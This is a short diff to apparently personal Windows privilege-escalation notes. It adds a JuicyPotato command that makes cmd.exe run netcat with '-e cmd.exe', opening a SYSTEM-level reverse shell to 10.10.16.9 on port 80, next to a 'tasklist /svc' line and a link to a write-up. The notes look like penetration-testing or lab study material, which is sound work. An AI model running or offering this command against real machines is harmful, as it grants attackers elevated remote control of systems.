@@ -2,6 +2,10 @@
 
 `tasklist /svc`
 
+```
+.\JuicyPotato.exe -t * -p c:\windows\system32\cmd.exe -a "/c c:\temp\nc.exe 10.10.16.9 80 -e cmd.exe" -l 1337
+````
+
 # Links
 https://infosecwriteups.com/privilege-escalation-in-windows-380bee3a2842
 
